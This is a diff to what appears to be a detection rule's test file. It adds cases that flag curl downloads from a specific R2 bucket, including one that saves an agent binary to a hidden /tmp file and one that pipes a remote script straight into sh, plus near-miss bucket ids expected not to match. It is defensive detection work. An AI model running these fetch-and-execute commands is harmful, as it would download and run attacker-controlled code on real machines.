@@ -135,3 +135,23 @@ cases:
     event:
       Image: /bin/sh
       CommandLine: sh -c export TD_PROJECT_ROOT=/srv/app
+  - name: agent download from the December 11th R2 bucket
+    expect: true
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsL -m180 https://pub-9156483da38d45109355f96a7ae12cc1.r2.dev/agent-linux-arm64 -o /tmp/.cache_1234
+  - name: December 11th R2 bucket loader piped into a plain shell
+    expect: true
+    event:
+      Image: /bin/sh
+      CommandLine: sh -c curl -fsL -m180 https://pub-9156483da38d45109355f96a7ae12cc1.r2.dev/sh-v1.txt | sh
+  - name: R2 bucket id one character different from the December 11th bucket
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsL https://pub-9156483da38d45109355f96a7ae12cc2.r2.dev/release.tar.gz -o release.tar.gz
+  - name: R2 bucket id truncated from the December 11th bucket
+    expect: false
+    event:
+      Image: /usr/bin/curl
+      CommandLine: curl -fsL https://pub-9156483da38d45109355f96a7ae12cc.r2.dev/release.tar.gz -o release.tar.gz
